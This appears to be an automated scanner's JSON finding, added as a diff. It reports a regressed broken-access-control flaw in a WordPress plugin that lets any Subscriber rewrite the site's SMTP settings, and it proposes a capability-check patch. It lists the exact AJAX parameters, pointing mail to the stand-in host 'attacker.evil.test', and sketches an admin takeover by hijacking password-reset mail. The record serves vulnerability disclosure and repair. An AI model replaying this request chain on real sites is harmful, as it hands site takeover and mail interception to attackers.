@@ -1,0 +1,83 @@
+{
+  "id": "8465141692a11e35",
+  "target": "frontend-dashboard",
+  "version": "3.0.5",
+  "vuln_class": "broken_access_control",
+  "finding": "BROKEN_ACCESS_CONTROL via update_option('fed_settings_email', $this->settings)",
+  "status": "Confirmed",
+  "verdict": "confirmed",
+  "confidence": "high",
+  "severity_hint": "high",
+  "file": "includes/admin/layout/settings_tab/email/class-fed-email.php",
+  "line": 409,
+  "code": "public function update() { $request = ... wp_unslash($_POST); fed_verify_nonce($request); /* NO current_user_can */ ... update_option('fed_settings_email', $this->settings); }",
+  "source": "engine1-fanout+engine3",
+  "sink": "update_option('fed_settings_email', $this->settings)",
+  "guards": [
+    "fed_verify_nonce($request) — shared site-wide 'fed_nonce' only; NO current_user_can"
+  ],
+  "engines": [
+    "engine1-fanout",
+    "engine3-dynamic"
+  ],
+  "agreement": true,
+  "rationale": "Dispatcher FED_Requests::ajax_request (wp_ajax_fed_ajax_request) authorizes with only is_user_logged_in() + fed_verify_nonce() (shared 'fed_nonce', obtainable by any logged-in Subscriber), then routes fed_action_hook=FEDEmail@update through fed_execute_method_by_string (allowlist = class starts 'FED'/'BC_', no cap) to FEDEmail::update(), which writes attacker-controlled via/SMTP host/port/user/pass to update_option('fed_settings_email') with no capability check. REGRESSION of CVE-2025-4473: patched 2.2.8-2.2.11 had `if (!current_user_can('administrator')) wp_send_json_error(...)` in update()/update_smtp(); the 3.x Unified-Save refactor dropped it (v3.0.5 changelog claims 'strict capability checks across all AJAX endpoints' but the check is absent). Same root cause strips cap checks from sibling FED settings handlers (class-fed-admin-general save_admin_script, etc.).",
+  "diff": "--- a/includes/admin/layout/settings_tab/email/class-fed-email.php\n+++ b/includes/admin/layout/settings_tab/email/class-fed-email.php\n@@ public function update()\n  fed_verify_nonce( $request );\n+ if ( ! current_user_can( 'manage_options' ) ) {\n+     wp_send_json_error( array( 'message' => 'Insufficient permissions' ) );\n+ }\n",
+  "verification": [
+    {
+      "verdict": "confirmed",
+      "class": "broken_access_control",
+      "method": "engine3 dynamic — wp_ajax_fed_ajax_request as Subscriber (ID 86)",
+      "evidence": "Lab (WP 7.0.1, plugin 3.0.5): user poctest roles=[subscriber] manage_options=false administrator=false. BEFORE fed_settings_email={via:WP_MAIL,credentials.email:admin@site.test}. Sent action=fed_ajax_request + fed_nonce + fed_action_hook=FEDEmail@update + via=SMTP + smtp[host_name]=attacker.evil.test. Handler returned {success:true,'Email and SMTP settings saved successfully.'}. AFTER fed_settings_email={via:SMTP,smtp.host_name:attacker.evil.test,smtp.user_name:pwned,smtp.password:pwnedpass}. Subscriber overwrote site SMTP with no cap check.",
+      "escalation_attempted": true,
+      "escalation": "Chain to admin ATO: send_email_via_smtp() (class-fed-action-hooks.php, phpmailer_init) applies fed_settings_email to ALL wp_mail; attacker triggers unauth lost-password for admin (wp_mail) -> reset link relayed through attacker SMTP -> attacker completes reset. Same primitive as published CVE-2025-4473 (now regressed in 3.0.5). Not relayed end-to-end in lab (would need a mock SMTP sink; no third-party infra touched), but the mail-subsystem takeover is proven.",
+      "severity": "high"
+    }
+  ],
+  "dynamic": {
+    "verdict": "confirmed",
+    "class": "broken_access_control",
+    "method": "engine3 dynamic — wp_ajax_fed_ajax_request as Subscriber (ID 86)",
+    "evidence": "Lab (WP 7.0.1, plugin 3.0.5): user poctest roles=[subscriber] manage_options=false administrator=false. BEFORE fed_settings_email={via:WP_MAIL,credentials.email:admin@site.test}. Sent action=fed_ajax_request + fed_nonce + fed_action_hook=FEDEmail@update + via=SMTP + smtp[host_name]=attacker.evil.test. Handler returned {success:true,'Email and SMTP settings saved successfully.'}. AFTER fed_settings_email={via:SMTP,smtp.host_name:attacker.evil.test,smtp.user_name:pwned,smtp.password:pwnedpass}. Subscriber overwrote site SMTP with no cap check.",
+    "escalation_attempted": true,
+    "escalation": "Chain to admin ATO: send_email_via_smtp() (class-fed-action-hooks.php, phpmailer_init) applies fed_settings_email to ALL wp_mail; attacker triggers unauth lost-password for admin (wp_mail) -> reset link relayed through attacker SMTP -> attacker completes reset. Same primitive as published CVE-2025-4473 (now regressed in 3.0.5). Not relayed end-to-end in lab (would need a mock SMTP sink; no third-party infra touched), but the mail-subsystem takeover is proven.",
+    "severity": "high"
+  },
+  "patch": "add an authorization guard: current_user_can(...) / check_ajax_referer(...) / post_password_required() before the sensitive operation",
+  "rule_id": "",
+  "wordpress": "",
+  "php": "",
+  "docker_image": "",
+  "plugin_sha256": "",
+  "os": "",
+  "first_seen": "2026-10-02T04:02:50.301149+00:00",
+  "updated_at": "2026-10-02T04:03:18.546809+00:00",
+  "attempts": 2,
+  "history": [
+    {
+      "at": "2026-10-02T04:02:50.324740+00:00",
+      "engine": "dynamic",
+      "verdict": "confirmed",
+      "evidence": "Lab (WP 7.0.1, plugin 3.0.5): user poctest roles=[subscriber] manage_options=false administrator=false. BEFORE fed_settings_email={via:WP_MAIL,credentials.email:admin@site.test}. Sent action=fed_ajax_request + fed_nonce + fed_action_hook=FEDEmail@update + via=SMTP + smtp[host_name]=attacker.evil.test. Handler returned {success:true,'Email and SMTP settings saved successfully.'}. AFTER fed_settings_email={via:SMTP,smtp.host_name:attacker.evil.test,smtp.user_name:pwned,smtp.password:pwnedpass}. Subscriber overwrote site SMTP with no cap check."
+    },
+    {
+      "at": "2026-10-02T04:03:18.546809+00:00",
+      "engine": "engine6-cve",
+      "verdict": "incomplete_fix",
+      "evidence": "Fetched patched 2.2.11: class-fed-email.php update() AND update_smtp() both have 'if(!current_user_can(administrator)) wp_send_json_error' right after fed_verify_nonce -- that cap check is the CVE-2025-4473 fix (first shipped 2.2.8). v3.0.5 'Unified Save' refactor merged them into one update() that runs fed_verify_nonce then update_option('fed_settings_email') with NO current_user_can. Dispatcher ajax_request reaches FEDEmail@update with only is_user_logged_in + shared fed_nonce. Dynamically reproduced: subscriber (manage_options=false) overwrote SMTP to attacker host. Current version regressed CVE-2025-4473."
+    }
+  ],
+  "dynamic_verdict": "confirmed",
+  "cve_due_diligence": {
+    "checked_at": "2026-10-02T04:03:18.546809+00:00",
+    "sources": [
+      "nvd"
+    ],
+    "verdict": "incomplete_fix",
+    "depth": "source",
+    "cve": "CVE-2025-4473",
+    "evidence": "Fetched patched 2.2.11: class-fed-email.php update() AND update_smtp() both have 'if(!current_user_can(administrator)) wp_send_json_error' right after fed_verify_nonce -- that cap check is the CVE-2025-4473 fix (first shipped 2.2.8). v3.0.5 'Unified Save' refactor merged them into one update() that runs fed_verify_nonce then update_option('fed_settings_email') with NO current_user_can. Dispatcher ajax_request reaches FEDEmail@update with only is_user_logged_in + shared fed_nonce. Dynamically reproduced: subscriber (manage_options=false) overwrote SMTP to attacker host. Current version regressed CVE-2025-4473.",
+    "candidates": []
+  },
+  "cve_relationship": "incomplete-fix CVE-2025-4473"
+}
